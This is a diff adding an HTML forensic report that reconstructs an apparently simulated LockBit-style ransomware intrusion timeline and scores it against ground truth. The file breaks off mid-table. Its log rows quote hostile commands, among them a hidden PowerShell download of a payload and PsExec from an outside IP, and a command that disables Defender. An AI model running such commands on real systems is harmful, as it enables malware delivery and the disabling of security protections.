@@ -1,0 +1,1395 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trust Reconstruction S0</title>
+<style>
+  :root {
+    color-scheme: dark;
+    --bg: #0d1016; --panel: #151a23; --panel-2: #1b212c; --line: #283040;
+    --text: #e4e8ef; --muted: #8d97a8; --faint: #5f6878;
+    --hi: #3fb950; --hi-bg: rgba(63,185,80,.14);
+    --mid: #d29922; --mid-bg: rgba(210,153,34,.14);
+    --lo: #f85149; --lo-bg: rgba(248,81,73,.14);
+    --stomp: #bc8cff; --stomp-bg: rgba(188,140,255,.13);
+    --clock: #58a6ff; --clock-bg: rgba(88,166,255,.13);
+    --mono: ui-monospace, "Cascadia Code", "SFMono-Regular", Consolas, monospace;
+  }
+  * { box-sizing: border-box; }
+  body { margin: 0; background: var(--bg); color: var(--text);
+         font: 14px/1.5 system-ui, -apple-system, "Segoe UI", Roboto, sans-serif; }
+  main { max-width: 1320px; margin: 0 auto; padding: 28px 16px 60px; }
+  h1 { font-size: 22px; margin: 0 0 4px; letter-spacing: -.01em; }
+  h2 { font-size: 13px; text-transform: uppercase; letter-spacing: .08em; color: var(--muted);
+       margin: 34px 0 12px; font-weight: 600; }
+  .sub { color: var(--muted); margin: 0; }
+  .meta { color: var(--faint); font-size: 12px; margin-top: 6px; }
+  header { display: flex; justify-content: space-between; gap: 16px; flex-wrap: wrap; align-items: flex-start; }
+  .chip { display: inline-block; padding: 3px 10px; border-radius: 999px; font-size: 12px; font-weight: 600;
+          border: 1px solid var(--line); background: var(--panel); white-space: nowrap; }
+  .chip.ok { color: var(--hi); border-color: rgba(63,185,80,.4); }
+  .chip.bad { color: var(--lo); border-color: rgba(248,81,73,.5); }
+
+  .alerts { display: grid; gap: 8px; }
+  .alert { border: 1px solid var(--line); border-left: 4px solid; border-radius: 8px; padding: 10px 14px;
+           background: var(--panel); }
+  .alert .head { display: flex; gap: 10px; flex-wrap: wrap; align-items: baseline; }
+  .alert .kind { font-weight: 700; font-family: var(--mono); font-size: 13px; }
+  .alert .where { color: var(--muted); font-size: 12px; }
+  .alert p { margin: 4px 0 0; color: var(--text); }
+  .alert.crit { border-left-color: var(--lo); background: linear-gradient(90deg, var(--lo-bg), var(--panel) 40%); }
+  .alert.crit .kind { color: var(--lo); }
+  .alert.warn { border-left-color: var(--mid); background: linear-gradient(90deg, var(--mid-bg), var(--panel) 40%); }
+  .alert.warn .kind { color: var(--mid); }
+  .alert.stomp { border-left-color: var(--stomp); background: linear-gradient(90deg, var(--stomp-bg), var(--panel) 40%); }
+  .alert.stomp .kind { color: var(--stomp); }
+  .alert.clock { border-left-color: var(--clock); background: linear-gradient(90deg, var(--clock-bg), var(--panel) 40%); }
+  .alert.clock .kind { color: var(--clock); }
+  .alert.clean { border-left-color: var(--hi); }
+  .alert.clean .kind { color: var(--hi); }
+
+  .cards { display: grid; grid-template-columns: repeat(auto-fit, minmax(170px, 1fr)); gap: 10px; }
+  .card { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 12px 14px; }
+  .card .label { color: var(--muted); font-size: 12px; }
+  .card .value { font-size: 24px; font-weight: 650; font-variant-numeric: tabular-nums; margin-top: 2px; }
+  .card .note { color: var(--faint); font-size: 12px; }
+
+  .scroll { overflow-x: auto; border: 1px solid var(--line); border-radius: 10px; background: var(--panel); }
+  table { border-collapse: collapse; width: 100%; }
+  th, td { padding: 7px 10px; text-align: left; border-bottom: 1px solid var(--line); vertical-align: top; }
+  th { font-size: 12px; color: var(--muted); font-weight: 600; background: var(--panel-2); position: sticky; top: 0; }
+  tr:last-child td { border-bottom: 0; }
+  td.num, th.num { text-align: right; font-variant-numeric: tabular-nums; }
+  .mono { font-family: var(--mono); font-size: 12px; }
+
+  .badge { display: inline-block; min-width: 48px; text-align: center; padding: 2px 8px; border-radius: 6px;
+           font-family: var(--mono); font-size: 12px; font-weight: 600; }
+  .badge.hi { color: var(--hi); background: var(--hi-bg); }
+  .badge.mid { color: var(--mid); background: var(--mid-bg); }
+  .badge.lo { color: var(--lo); background: var(--lo-bg); }
+  .phase { display: inline-block; padding: 1px 7px; border-radius: 5px; font-size: 11px; font-weight: 600;
+           border: 1px solid var(--line); color: var(--text); white-space: nowrap; }
+  .flag { display: inline-block; margin: 1px 3px 1px 0; padding: 0 6px; border-radius: 4px; font-size: 10.5px;
+          font-family: var(--mono); background: var(--panel-2); color: var(--muted); border: 1px solid var(--line); }
+  .flag.TIMESTOMPING_SUSPECTED, .flag.TIMESTOMP_ARTIFACT { color: var(--stomp); border-color: rgba(188,140,255,.4); }
+  .flag.CLOCK_CORRECTED { color: var(--clock); border-color: rgba(88,166,255,.4); }
+  .flag.LOG_CLEARED { color: var(--lo); border-color: rgba(248,81,73,.4); }
+
+  .killchain td, .killchain th { text-align: center; }
+  .killchain td:first-child, .killchain th:first-child { text-align: left; font-weight: 600; }
+  .cell-empty { color: var(--faint); }
+  .missed { color: var(--lo); font-size: 11px; font-weight: 700; letter-spacing: .04em; border: 1px dashed var(--lo);
+            border-radius: 6px; padding: 2px 8px; }
+  .spurious { outline: 1px dashed var(--mid); outline-offset: 2px; }
+  .tactic { display: block; color: var(--faint); font-size: 10.5px; font-weight: 500; }
+
+  .toolbar { display: flex; gap: 16px; align-items: center; flex-wrap: wrap; margin-bottom: 10px; color: var(--muted); font-size: 13px; }
+  .toolbar label { display: inline-flex; gap: 6px; align-items: center; cursor: pointer; }
+  tr.benign td { color: var(--muted); }
+  tr.benign .badge { opacity: .7; }
+  table.only-mapped tr.benign { display: none; }
+  .raw { color: var(--faint); text-decoration: line-through; display: block; }
+  .shift { color: var(--clock); }
+  .legend { color: var(--muted); font-size: 12px; line-height: 1.7; }
+  .legend code { font-family: var(--mono); color: var(--text); }
+  .status-ok { color: var(--hi); font-weight: 600; }
+  .status-bad { color: var(--lo); font-weight: 600; }
+</style>
+</head>
+<body>
+<main>
+  <header>
+    <div>
+      <h1>Ransomware Trust Reconstruction &middot; S0</h1>
+      <p class="sub">Clean LockBit-style intrusion (no anti-forensics)</p>
+      <p class="meta">Generated 2026-12-09 06:04:21 UTC &middot; ransomware-trust-reconstructor v0.1.0 &middot;
+        91 events (43 mapped to ATT&amp;CK) &middot; 67 duplicate views merged</p>
+    </div>
+    <span class="chip ok">Evidence integrity verified</span>
+  </header>
+
+  <h2>Tamper &amp; gap alerts</h2>
+  <div class="alerts">
+    <div class="alert clean"><div class="head"><span class="kind">NO ANTI-FORENSIC INDICATORS</span></div>
+      <p>No log clearing, silent channels, timestomping or clock manipulation detected.</p></div>
+  </div>
+
+  <h2>Evaluation against ground truth</h2>
+  <div class="cards">
+    <div class="card"><div class="label">Ordering accuracy</div><div class="value">1.000</div>
+      <div class="note">raw timestamps 1.000 &middot; 900 pairs</div></div>
+    <div class="card"><div class="label">Phase precision</div><div class="value">1.000</div>
+      <div class="note">event level, micro-averaged</div></div>
+    <div class="card"><div class="label">Phase recall</div><div class="value">1.000</div>
+      <div class="note">43/43 malicious events survived</div></div>
+    <div class="card"><div class="label">Tamper-detection recall</div><div class="value">n/a</div>
+      <div class="note">0/0 injected artefacts</div></div>
+    <div class="card"><div class="label">False positives</div><div class="value">0</div>
+      <div class="note">of 0 findings</div></div>
+    <div class="card"><div class="label">Brier score</div><div class="value">0.0001</div>
+      <div class="note">9 claims &middot; lower is better</div></div>
+  </div>
+
+  <h2>Kill chain &middot; claim confidence by host</h2>
+  <div class="scroll">
+    <table class="killchain">
+      <thead><tr><th>Host</th><th>Initial Access<span class="tactic">TA0001</span></th><th>Execution<span class="tactic">TA0002</span></th><th>Defense Evasion<span class="tactic">TA0005</span></th><th>Credential Access<span class="tactic">TA0006</span></th><th>Lateral Movement<span class="tactic">TA0008</span></th><th>Impact<span class="tactic">TA0040</span></th></tr></thead>
+      <tbody>
+        <tr><td>DC01</td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+            <span class="badge hi"
+                  title="2 supporting events">0.997</span>
+          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+        </tr>
+        <tr><td>WS01</td>
+          <td>
+            <span class="badge hi"
+                  title="5 supporting events">1.000</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="7 supporting events">1.000</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="2 supporting events">0.978</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="4 supporting events">0.999</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="3 supporting events">0.997</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="9 supporting events">1.000</span>
+          </td>
+        </tr>
+        <tr><td>WS02</td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+<span class="cell-empty">&mdash;</span>          </td>
+          <td>
+            <span class="badge hi"
+                  title="3 supporting events">0.997</span>
+          </td>
+          <td>
+            <span class="badge hi"
+                  title="8 supporting events">1.000</span>
+          </td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2>Reconstructed claims</h2>
+  <div class="scroll">
+    <table>
+      <thead><tr><th>Phase</th><th>Host</th><th>Window (UTC, corrected)</th><th class="num">Events</th><th class="num">C_claim</th><th>Statement</th></tr></thead>
+      <tbody>
+        <tr><td><span class="phase">Initial Access</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 01:02:00.117<br>2026-03-14 01:05:03.872</td>
+          <td class="num">5</td>
+          <td class="num"><span class="badge hi">1.000</span></td>
+          <td>Initial Access (TA0001) on WS01 between 01:02:00 and 01:05:03 UTC, supported by 5 event(s).</td></tr>
+        <tr><td><span class="phase">Execution</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 01:09:00.251<br>2026-03-14 01:12:25.032</td>
+          <td class="num">7</td>
+          <td class="num"><span class="badge hi">1.000</span></td>
+          <td>Execution (TA0002) on WS01 between 01:09:00 and 01:12:25 UTC, supported by 7 event(s).</td></tr>
+        <tr><td><span class="phase">Defense Evasion</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 01:18:00.089<br>2026-03-14 01:18:18.767</td>
+          <td class="num">2</td>
+          <td class="num"><span class="badge hi">0.978</span></td>
+          <td>Defense Evasion (TA0005) on WS01 between 01:18:00 and 01:18:18 UTC, supported by 2 event(s).</td></tr>
+        <tr><td><span class="phase">Credential Access</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 01:30:00.855<br>2026-03-14 01:30:12.558</td>
+          <td class="num">4</td>
+          <td class="num"><span class="badge hi">0.999</span></td>
+          <td>Credential Access (TA0006) on WS01 between 01:30:00 and 01:30:12 UTC, supported by 4 event(s).</td></tr>
+        <tr><td><span class="phase">Lateral Movement</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 01:40:00.134<br>2026-03-14 01:46:02.754</td>
+          <td class="num">3</td>
+          <td class="num"><span class="badge hi">0.997</span></td>
+          <td>Lateral Movement (TA0008) on WS01 between 01:40:00 and 01:46:02 UTC, supported by 3 event(s).</td></tr>
+        <tr><td><span class="phase">Lateral Movement</span></td><td>DC01</td>
+          <td class="mono">2026-03-14 01:40:18.173<br>2026-03-14 01:40:30.277</td>
+          <td class="num">2</td>
+          <td class="num"><span class="badge hi">0.997</span></td>
+          <td>Lateral Movement (TA0008) on DC01 between 01:40:18 and 01:40:30 UTC, supported by 2 event(s).</td></tr>
+        <tr><td><span class="phase">Lateral Movement</span></td><td>WS02</td>
+          <td class="mono">2026-03-14 01:46:18.553<br>2026-03-14 01:47:00.222</td>
+          <td class="num">3</td>
+          <td class="num"><span class="badge hi">0.997</span></td>
+          <td>Lateral Movement (TA0008) on WS02 between 01:46:18 and 01:47:00 UTC, supported by 3 event(s).</td></tr>
+        <tr><td><span class="phase">Impact</span></td><td>WS02</td>
+          <td class="mono">2026-03-14 01:58:00.747<br>2026-03-14 02:02:00.421</td>
+          <td class="num">8</td>
+          <td class="num"><span class="badge hi">1.000</span></td>
+          <td>Impact (TA0040) on WS02 between 01:58:00 and 02:02:00 UTC, supported by 8 event(s).</td></tr>
+        <tr><td><span class="phase">Impact</span></td><td>WS01</td>
+          <td class="mono">2026-03-14 02:06:00.943<br>2026-03-14 02:10:00.097</td>
+          <td class="num">9</td>
+          <td class="num"><span class="badge hi">1.000</span></td>
+          <td>Impact (TA0040) on WS01 between 02:06:00 and 02:10:00 UTC, supported by 9 event(s).</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2>Reconstructed timeline</h2>
+  <div class="toolbar">
+    <label><input type="checkbox" id="onlyMapped" checked> Only ATT&amp;CK-mapped events</label>
+    <span>Badges: <span class="badge hi">&ge; 0.80</span> <span class="badge mid">0.50&ndash;0.79</span> <span class="badge lo">&lt; 0.50</span></span>
+  </div>
+  <div class="scroll">
+    <table id="timeline" class="only-mapped">
+      <thead><tr><th>Time (UTC, corrected)</th><th>Host</th><th>Artefact</th><th>Detail</th><th>Phase</th>
+        <th class="num">R</th><th class="num">K</th><th class="num">T</th><th class="num">C</th><th>Flags</th></tr></thead>
+      <tbody>
+        <tr class="benign">
+          <td class="mono">2026-01-22 15:02:41.090</td>
+          <td>WS02</td>
+          <td class="mono">$MFT $FN<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Budget_2026.xlsx.lockbit [Creation Time]</td>
+          <td></td>
+          <td class="num mono">0.70</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.70</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-01-22 15:02:41.090</td>
+          <td>WS02</td>
+          <td class="mono">$MFT $SI<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Budget_2026.xlsx.lockbit [Creation Time]</td>
+          <td></td>
+          <td class="num mono">0.55</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.55</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-02-10 09:14:07.518</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $FN<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Q1_report.docx.lockbit [Creation Time]</td>
+          <td></td>
+          <td class="num mono">0.70</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.70</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-02-10 09:14:07.518</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $SI<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Q1_report.docx.lockbit [Creation Time]</td>
+          <td></td>
+          <td class="num mono">0.55</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.55</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:51:29.161</td>
+          <td>WS01</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: WinHTTP Web Proxy Auto-Discovery Service; param2: running</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:52:17.609</td>
+          <td>WS02</td>
+          <td class="mono">Security 4672<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">[4672] Special privileges assigned to new logon. SubjectUserName: SYSTEM; PrivilegeList: SeAssignPrimaryTokenPrivilege SeTcbPrivilege</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:54:02.158</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Windows\system32\SearchProtocolHost.exe&#34; Global\UsGthrFltPipeMssGthrPipe5</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:56:01.861</td>
+          <td>WS01</td>
+          <td class="mono">Security 4634<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice type 7 from</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:56:52.960</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 00:59:01.384</td>
+          <td>DC01</td>
+          <td class="mono">Security 4769<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">bob@CORP.LOCAL type ? from ::ffff:10.0.10.22</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:02:00.117</td>
+          <td>WS01</td>
+          <td class="mono">Security 4625<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">administrator type 10 from 185.220.101.47</td>
+          <td><span class="phase">Initial Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:02:36.974</td>
+          <td>WS01</td>
+          <td class="mono">Security 4625<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">admin type 10 from 185.220.101.47</td>
+          <td><span class="phase">Initial Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:03:07.986</td>
+          <td>WS01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice type 7 from 127.0.0.1</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:03:12.380</td>
+          <td>WS01</td>
+          <td class="mono">Security 4625<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">svc_backup type 10 from 185.220.101.47</td>
+          <td><span class="phase">Initial Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:03:16.083</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:05:00.921</td>
+          <td>WS01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">svc_backup type 10 from 185.220.101.47</td>
+          <td><span class="phase">Initial Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:05:03.872</td>
+          <td>WS01</td>
+          <td class="mono">RDP-LSM 21<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">CORP\svc_backup from 185.220.101.47</td>
+          <td><span class="phase">Initial Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:06:22.765</td>
+          <td>WS02</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: WinHTTP Web Proxy Auto-Discovery Service; param2: stopped</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:09:00.251</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">whoami /all</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:10:45.915</td>
+          <td>DC01</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: WinHTTP Web Proxy Auto-Discovery Service; param2: running</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:00.252</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">powershell.exe -nop -w hidden -c &#34;iwr http://185.220.101.47/lb3.exe -OutFile C:\ProgramData\lb3.exe; iwr http://185.220.101.47/PsExec64.exe -OutFil...</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:02.032</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">powershell.exe -nop -w hidden -c &#34;iwr http://185.220.101.47/lb3.exe -OutFile C:\ProgramData\lb3.exe; iwr http://185.220.101.47/PsExec64.exe -OutFil...</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:24.992</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $FN<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\ProgramData\lb3.exe [Creation Time]</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.70</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.70</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:24.992</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $SI<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\ProgramData\lb3.exe [Creation Time]</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.55</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.55</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:24.994</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\ProgramData\lb3.exe [FILE_CREATE]</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:12:25.032</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 11<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">file C:\ProgramData\lb3.exe</td>
+          <td><span class="phase">Execution</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:12:38.266</td>
+          <td>WS01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice type 7 from 127.0.0.1</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:13:56.290</td>
+          <td>DC01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">WS02$ type 3 from 10.0.10.22</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:15:31.591</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">powershell.exe -ExecutionPolicy Bypass -File &#34;C:\Program Files\CorpIT\inventory.ps1&#34;</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:15:36.671</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Windows\system32\SearchProtocolHost.exe&#34; Global\UsGthrFltPipeMssGthrPipe5</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:18:00.089</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true -DisableIOAVProtection $true</td>
+          <td><span class="phase">Defense Evasion</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:18:18.767</td>
+          <td>WS01</td>
+          <td class="mono">Defender 5001<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">[5001] Real-time Protection is disabled. Product Name: Microsoft Defender Antivirus</td>
+          <td><span class="phase">Defense Evasion</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
